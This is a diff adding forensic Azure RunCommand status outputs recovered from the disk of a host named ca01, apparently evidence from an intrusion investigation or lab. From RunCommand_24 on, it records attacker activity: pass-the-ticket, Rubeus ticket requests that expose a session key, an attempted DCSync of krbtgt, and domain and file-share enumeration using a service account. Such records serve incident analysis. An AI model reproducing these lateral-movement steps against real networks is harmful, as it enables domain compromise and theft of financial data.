@@ -1,0 +1,483 @@
+# ca01 — Azure RunCommand (Microsoft.CPlat.Core.RunCommandWindows 1.1.23) STATUS OUTPUTS
+# Source: osdisk-ca01.vhd:/Packages/Plugins/Microsoft.CPlat.Core.RunCommandWindows/1.1.23/Status/NN.status
+# Read-only via guestfish. Credential values REDACTED. RunCommand_NN names are the lab/platform sequence; 6-22 predate the intrusion.
+
+===== RunCommand_6  timestampUTC=2026-12-05T20:24:37.2718932Z  status=success =====
+--- StdOut ---
+Name   Status StartType
+----   ------ ---------
+Sense Running Automatic
+
+
+
+sensor dir: absent
+
+===== RunCommand_7  timestampUTC=2026-12-05T20:26:21.8669683Z  status=success =====
+--- StdOut ---
+Name            Id StartTime           
+----            -- ---------           
+MsSense       5396 12/5/2026 1:27:00 PM
+SenseIdentity 5548 12/5/2026 8:07:05 PM
+SenseIR       4792 12/5/2026 8:17:29 PM
+SenseNdr      5700 12/5/2026 8:07:06 PM
+SenseTVM      4324 12/5/2026 1:32:50 PM
+
+
+
+
+
+
+TimeCreated : 12/5/2026 8:07:05 PM
+Id          : 501
+m           : Windows Defender Advanced Threat Protection orchestrator performed: 0x0 successfully. Identifier: 
+              SenseIdentity.
+
+TimeCreated : 12/5/2026 8:07:05 PM
+Id          : 501
+m           : Windows Defender Advanced Threat Protection orchestrator performed: 0x2 successfully. Identifier: 
+              SenseIdentity.
+
+===== RunCommand_23  timestampUTC=2026-12-06T18:41:54.3619021Z  status=success =====
+--- StdOut ---
+Certification Services                  Success and Failure
+AuditFilter: HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\CertSvc\Configuration\MizanChain-Root-CA\AuditFilter:   AuditFilter REG_DWORD = 7f (127)
+CertSvc: Running
+4886/4887 local 7d: 5
+
+===== RunCommand_24  timestampUTC=2026-12-06T21:09:11.7505823Z  status=success =====
+--- StdOut ---
+=== WHO
+nt authority\system
+k=
+=== PURGE
+
+Current LogonId is 0:0x3e7
+	Deleting all tickets:
+	Ticket(s) purged!
+
+=== PTT
+[+] Ticket successfully imported!
+=== KLIST
+#0>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM
+	Server: krbtgt/corp.mizanchain.com @ CORP.MIZANCHAIN.COM
+=== DIR
+dir : Cannot find path '\\dc01\C$' because it does not exist.
+At C:\Temp\job.ps1:9 char:12
++ "=== DIR"; dir \\dc01\C$ 2>&1 | Select-Object -First 3 | Out-String
++            ~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : ObjectNotFound: (\\dc01\C$:String) [Get-ChildItem], ItemNotFoundException
+    + FullyQualifiedErrorId : PathNotFound,Microsoft.PowerShell.Commands.GetChildItemCommand
+ 
+
+=== MARKER
+powershell.exe : Out-File : The specified network name is no longer available.
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script24.ps1:2 char:49
++ ... b.ps1',$b); & powershell -NoProfile -ExecutionPolicy Bypass -File C:\ ...
++                 ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (Out-File : The ...nger available.:String) [], RemoteException
+    + FullyQualifiedErrorId : NativeCommandError
+ 
+At C:\Temp\job.ps1:12 char:59
++ ... ormat o)) | Out-File -Encoding ascii \\dc01\C$\Windows\Temp\artex_esc ...
++                 ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : OpenError: (:) [Out-File], IOException
+    + FullyQualifiedErrorId : FileOpenFailure,Microsoft.PowerShell.Commands.OutFileCommand
+ 
+rc=0
+Get-Content : Cannot find path '\\dc01\C$\Windows\Temp\artex_esc1_ca.txt' because it does not exist.
+At C:\Temp\job.ps1:13 char:21
++ ... =$LASTEXITCODE"; Get-Content \\dc01\C$\Windows\Temp\artex_esc1_ca.txt
++                      ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : ObjectNotFound: (\\dc01\C$\Windows\Temp\artex_esc1_ca.txt:String) [Get-Content], ItemNot 
+   FoundException
+    + FullyQualifiedErrorId : PathNotFound,Microsoft.PowerShell.Commands.GetContentCommand
+ 
+=== DCSYNC_KRBTGT
+ERROR kull_m_rpc_drsr_getDCBind ; RPC Exception 0x00000721 (1825)
+
+===== RunCommand_25  timestampUTC=2026-12-06T21:09:54.33777Z  status=success =====
+--- StdOut ---
+=== ASKTGS
+
+   ______        _                      
+  (_____ \      | |                     
+   _____) )_   _| |__  _____ _   _  ___ 
+  |  __  /| | | |  _ \| ___ | | | |/___)
+  | |  \ \| |_| | |_) ) ____| |_| |___ |
+  |_|   |_|____/|____/|_____)____/(___/
+
+  v2.3.3 
+
+[*] Action: Ask TGS
+
+
+[X] A /ticket:X needs to be supplied!
+
+
+=== KLIST
+#0>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM
+	Server: krbtgt/corp.mizanchain.com @ CORP.MIZANCHAIN.COM
+=== NETVIEW
+net : System error 53 has occurred.
+At C:\Temp\job.ps1:6 char:16
++ "=== NETVIEW"; net view \\dc01 2>&1 | Out-String
++                ~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (System error 53 has occurred.:String) [], RemoteException
+    + FullyQualifiedErrorId : NativeCommandError
+ 
+
+The network path was not found.
+
+
+=== IPC
+net : System error 64 has occurred.
+At C:\Temp\job.ps1:7 char:12
++ "=== IPC"; net use \\dc01\IPC$ 2>&1 | Out-String
++            ~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (System error 64 has occurred.:String) [], RemoteException
+    + FullyQualifiedErrorId : NativeCommandError
+ 
+
+The specified network name is no longer available.
+
+===== RunCommand_26  timestampUTC=2026-12-06T21:10:27.7935262Z  status=success =====
+--- StdOut ---
+=== ASKTGS
+CIPAL)
+  UserRealm                :  CORP.MIZANCHAIN.COM
+  StartTime                :  12/6/2026 9:10:27 PM
+  EndTime                  :  12/7/2026 7:03:01 AM
+  RenewTill                :  12/13/2026 9:03:01 PM
+  Flags                    :  name_canonicalize, ok_as_delegate, pre_authent, renewable, forwardable
+  KeyType                  :  aes256_cts_hmac_sha1
+  Base64(key)              :  d6oSDG/q4ciNnFKTgJEo/rGj/ocHADDcBNhMEyRVCAc=
+
+
+
+=== KLIST
+#0>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM
+	Server: krbtgt/corp.mizanchain.com @ CORP.MIZANCHAIN.COM
+#1>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM
+	Server: cifs/dc01.corp.mizanchain.com @ CORP.MIZANCHAIN.COM
+#2>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM
+	Server: netlogon/dc01.corp.mizanchain.com/corp.mizanchain.com @ CORP.MIZANCHAIN.COM
+=== DIR_FQDN
+dir : Cannot find path '\\dc01.corp.mizanchain.com\C$' because it does not exist.
+At C:\Temp\job.ps1:6 char:17
++ "=== DIR_FQDN"; dir \\dc01.corp.mizanchain.com\C$ 2>&1 | Select-Objec ...
++                 ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : ObjectNotFound: (\\dc01.corp.mizanchain.com\C$:String) [Get-ChildItem], ItemNotFoundExce 
+   ption
+    + FullyQualifiedErrorId : PathNotFound,Microsoft.PowerShell.Commands.GetChildItemCommand
+ 
+
+=== DIR_IP
+dir : Access is denied
+At C:\Temp\job.ps1:7 char:15
++ "=== DIR_IP"; dir \\10.10.1.10\C$ 2>&1 | Select-Object -First 3 | Out ...
++               ~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : PermissionDenied: (\\10.10.1.10\C$:String) [Get-ChildItem], UnauthorizedAccessException
+    + FullyQualifiedErrorId : ItemExistsUnauthorizedAccessError,Microsoft.PowerShell.Commands.GetChildItemCommand
+ 
+dir : Cannot find path '\\10.10.1.10\C$' because it does not exist.
+At C:\Temp\job.ps1:7 char:15
++ "=== DIR_IP"; dir \\10.10.1.10\C$ 2>&1 | Select-Object -First 3 | Out ...
++               ~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : ObjectNotFound: (\\10.10.1.10\C$:String) [Get-ChildItem], ItemNotFoundException
+    + FullyQualifiedErrorId : PathNotFound,Microsoft.PowerShell.Commands.GetChildItemCommand
+
+===== RunCommand_27  timestampUTC=2026-12-06T21:10:58.1285332Z  status=success =====
+--- StdOut ---
+powershell.exe : At C:\Temp\job.ps1:5 char:1
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script27.ps1:2 char:49
++ ... b.ps1',$b); & powershell -NoProfile -ExecutionPolicy Bypass -File C:\ ...
++                 ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (At C:\Temp\job.ps1:5 char:1:String) [], RemoteException
+    + FullyQualifiedErrorId : NativeCommandError
+ 
++ "=== ADMININ
++ ~~~~~~~~~~~~
+The string is missing the terminator: ".
+    + CategoryInfo          : ParserError: (:) [], ParentContainsErrorRecordException
+    + FullyQualifiedErrorId : TerminatorExpectedAtEndOfString
+
+===== RunCommand_28  timestampUTC=2026-12-06T21:11:29.4371049Z  status=success =====
+--- StdOut ---
+=== NETLOGON
+dir : Cannot find path '\\dc01.corp.mizanchain.com\NETLOGON' because it does not exist.
+At C:\Temp\job.ps1:2 char:17
++ "=== NETLOGON"; dir \\dc01.corp.mizanchain.com\NETLOGON 2>&1 | Select ...
++                 ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : ObjectNotFound: (\\dc01.corp.mizanchain.com\NETLOGON:String) [Get-ChildItem], ItemNotFou 
+   ndException
+    + FullyQualifiedErrorId : PathNotFound,Microsoft.PowerShell.Commands.GetChildItemCommand
+ 
+
+=== MEMBEROF
+powershell.exe : Exception calling "FindOne" with "0" argument(s): "A local error has occurred.
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script28.ps1:2 char:49
++ ... b.ps1',$b); & powershell -NoProfile -ExecutionPolicy Bypass -File C:\ ...
++                 ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (Exception calli...r has occurred.:String) [], RemoteException
+    + FullyQualifiedErrorId : NativeCommandError
+ 
+"
+At C:\Temp\job.ps1:8 char:1
++ $r=$s.FindOne()
++ ~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (:) [], MethodInvocationException
+    + FullyQualifiedErrorId : DirectoryServicesCOMException
+ 
+Cannot index into a null array.
+At C:\Temp\job.ps1:9 char:1
++ $r.Properties['memberOf'] | % { $_ }
++ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : InvalidOperation: (:) [], RuntimeException
+    + FullyQualifiedErrorId : NullArray
+ 
+Cannot index into a null array.
+At C:\Temp\job.ps1:10 char:1
++ "PGID=" + $r.Properties['primaryGroupID'][0]
++ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : InvalidOperation: (:) [], RuntimeException
+    + FullyQualifiedErrorId : NullArray
+
+===== RunCommand_29  timestampUTC=2026-12-06T23:08:01.5558357Z  status=success =====
+--- StdOut ---
+=== USERS_ATTRS
+users count 0
+=== COMPUTERS_ATTRS
+computers count 0
+=== KWSEARCH
+kw count 0
+=== LAPS_SCHEMA
+laps count 0
+=== GPP
+xmlcount 0
+=== SCRIPTS
+
+=== KEYWORDS
+filecount 0
+=== DIRS
+--- StdErr ---
+Exception calling "FindAll" with "0" argument(s): "A local error has occurred.
+"
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script29.ps1:5 char:3
++   $res=$r.FindAll()
++   ~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (:) [], MethodInvocationException
+    + FullyQualifiedErrorId : DirectoryServicesCOMException
+ 
+Exception calling "FindAll" with "0" argument(s): "A local error has occurred.
+"
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script29.ps1:5 char:3
++   $res=$r.FindAll()
++   ~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (:) [], MethodInvocationException
+    + FullyQualifiedErrorId : DirectoryServicesCOMException
+ 
+Exception calling "FindAll" with "0" argument(s): "A local error has occurred.
+"
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script29.ps1:5 char:3
++   $res=$r.FindAll()
++   ~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (:) [], MethodInvocationException
+    + FullyQualifiedErrorId : DirectoryServicesCOMException
+ 
+Exception calling "FindAll" with "0" argument(s): "A local error has occurred.
+"
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script29.ps1:5 char:3
++   $res=$r.FindAll()
++   ~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (:) [], MethodInvocationException
+    + FullyQualifiedErrorId : DirectoryServicesCOMException
+
+===== RunCommand_30  timestampUTC=2026-12-06T23:08:46.9555364Z  status=success =====
+--- StdOut ---
+=== USERS_ATTRS
+users ERR Exception calling "FindAll" with "0" argument(s): "A local error has occurred.
+"
+=== COMPUTERS_ATTRS
+computers ERR Exception calling "FindAll" with "0" argument(s): "A local error has occurred.
+"
+=== KWSEARCH
+kw ERR Exception calling "FindAll" with "0" argument(s): "A local error has occurred.
+"
+=== ALLDESC_NONEMPTY
+any ERR Exception calling "FindAll" with "0" argument(s): "A local error has occurred.
+"
+=== GPP
+xmlcount 0
+=== SCRIPTS
+
+=== KEYWORDS
+filecount 0
+=== DIRS
+=== ROOT
+
+===== RunCommand_31  timestampUTC=2026-12-06T23:09:37.6219084Z  status=success =====
+--- StdOut ---
+whoami: nt authority\system
+host: ca01
+
+Domain              PartOfDomain
+------              ------------
+corp.mizanchain.com         True
+
+
+
+=== DCLOOKUP
+           DC: \\dc01.corp.mizanchain.com
+      Address: \\10.10.1.10
+     Dom Guid: 48802137-6cb0-417f-a504-c0694d25d4cd
+     Dom Name: corp.mizanchain.com
+  Forest Name: corp.mizanchain.com
+ Dc Site Name: Default-First-Site-Name
+Our Site Name: Default-First-Site-Name
+        Flags: PDC GC DS LDAP KDC TIMESERV WRITABLE DNS_DC DNS_DOMAIN DNS_FOREST CLOSE_SITE FULL_SECRET WS DS_8 DS_9 DS_10 KEYLIST DS_13
+The command completed successfully
+
+=== TCP389
+
+ComputerName             RemoteAddress TcpTestSucceeded
+------------             ------------- ----------------
+dc01.corp.mizanchain.com 10.10.1.10                True
+
+
+
+=== TCP636
+
+TcpTestSucceeded
+----------------
+            True
+
+
+
+=== NETUSE
+net : System error 64 has occurred.
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script31.ps1:10 char:1
++ net use \\dc01.corp.mizanchain.com\SYSVOL /user:corp.mizanchain.com\s ...
++ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (System error 64 has occurred.:String) [], RemoteException
+    + FullyQualifiedErrorId : NativeCommandError
+ 
+
+The specified network name is no longer available.
+
+
+dir:
+
+=== LDAPTEST
+dn=
+LDAPERR: Exception calling "FindAll" with "0" argument(s): "A local error has occurred.
+" | A local error has occurred.
+
+===== RunCommand_32  timestampUTC=2026-12-06T23:10:08.9612566Z  status=success =====
+--- StdOut ---
+=== SMB445
+
+TcpTestSucceeded
+----------------
+            True
+
+
+
+=== NETUSE_IP
+net : System error 5 has occurred.
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script32.ps1:4 char:1
++ net use \\10.10.1.10\SYSVOL /user:corp.mizanchain.com\svc_settle '<REDACTED-SVC-SETTLE-PASSWORD> ...
++ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (System error 5 has occurred.:String) [], RemoteException
+    + FullyQualifiedErrorId : NativeCommandError
+ 
+
+Access is denied.
+
+
+dirIP:
+
+=== LDPCONN
+LDPERR: Exception calling "Bind" with "0" argument(s): "The LDAP server is unavailable." | INNER: The LDAP server is unavailable.
+
+===== RunCommand_33  timestampUTC=2026-12-06T23:10:51.4241034Z  status=success =====
+--- StdOut ---
+=== NEG389
+ERR: Exception calling "Bind" with "0" argument(s): "The LDAP server is unavailable." | INNER: The LDAP server is unavailable.
+=== DE_SECURE
+ERR2: Exception setting "Password": "The following exception occurred while retrieving member "Password": "The user name or password is incorrect.
+"" | The following exception occurred while retrieving member "Password": "The user name or password is incorrect.
+"
+=== NETUSE_Z
+net : System error 5 has occurred.
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script33.ps1:26 char:1
++ net use Z: \\10.10.1.10\SYSVOL /user:corp.mizanchain.com\svc_settle ' ...
++ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (System error 5 has occurred.:String) [], RemoteException
+    + FullyQualifiedErrorId : NativeCommandError
+ 
+
+Access is denied.
+
+
+dir:
+
+=== FS01
+The command completed successfully.
+
+
+
+Name                              
+----                              
+DecemberSettlements-2026          
+Settlements                       
+Bank_Account_Register_2026.xlsx   
+Correspondent_Bank_Limits_2026.pdf
+FX_Rates_Daily_Nov2026.xlsx       
+
+
+
+=== SESSIONS
+New connections will be remembered.
+
+
+Status       Local     Remote                    Network
+
+-------------------------------------------------------------------------------
+OK           Y:        \\10.10.1.15\Treasury     Microsoft Windows Network
+The command completed successfully.
+
+===== RunCommand_34  timestampUTC=2026-12-06T23:11:22.4248847Z  status=success =====
+--- StdOut ---
+=== LDP_FQDN_SSL
+ERR: Exception calling "Bind" with "0" argument(s): "The LDAP server is unavailable."
+=== LDP_FQDN_NEG
+ERR: Exception calling "Bind" with "0" argument(s): "The LDAP server is unavailable."
+=== PSDRIVE
+ERR: The specified network name is no longer available
+=== VIEW_DC01
+net : System error 53 has occurred.
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script34.ps1:25 char:19
++ "=== VIEW_DC01"; (net view \\dc01.corp.mizanchain.com 2>&1 | Out-Stri ...
++                   ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (System error 53 has occurred.:String) [], RemoteException
+    + FullyQualifiedErrorId : NativeCommandError
+ 
+
+The network path was not found.
+
+
+=== VIEW_FS01
+Shared resources at \\10.10.1.15
+
+
+
+Share name  Type  Used as  Comment  
+
+-------------------------------------------------------------------------------
+Finance     Disk                    
+HR          Disk                    
+IT          Disk                    
+Projects    Disk                    
+Treasury    Disk  Y:                
+The command completed successfully.
+
